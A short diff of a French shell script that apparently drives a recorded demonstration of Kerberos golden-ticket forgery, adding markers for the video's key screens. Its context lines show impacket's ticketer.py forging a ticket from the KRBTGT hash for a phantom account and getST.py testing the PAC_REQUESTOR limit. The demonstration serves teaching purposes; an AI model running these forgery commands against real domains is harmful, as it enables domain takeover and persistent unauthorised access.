@@ -74,6 +74,7 @@ log "--- 2. Forge d'un ticket pour « $COMPTE_FANTOME » ---"
 log 'Aucun echange reseau : la cle suffit a fabriquer un ticket que le'
 log "controleur acceptera, parce qu'il ne verifie que la signature."
 
+ECRAN_CLE=1   # etape cle de la video : le ticket forge
 trace '20-ticketer-forge' \
     ticketer.py -nthash "$KRBTGT_NT" \
         -domain-sid "$DOMAIN_SID" \
@@ -146,6 +147,7 @@ log ''
 log "--- 5. Ou ce ticket s'arrete ---"
 
 if command -v getST.py >/dev/null 2>&1; then
+    ECRAN_CLE=1   # etape cle de la video : la limite PAC_REQUESTOR
     trace '23-limite-s4u2self' \
         getST.py -k -no-pass \
             -spn "cifs/$DC_FQDN" \
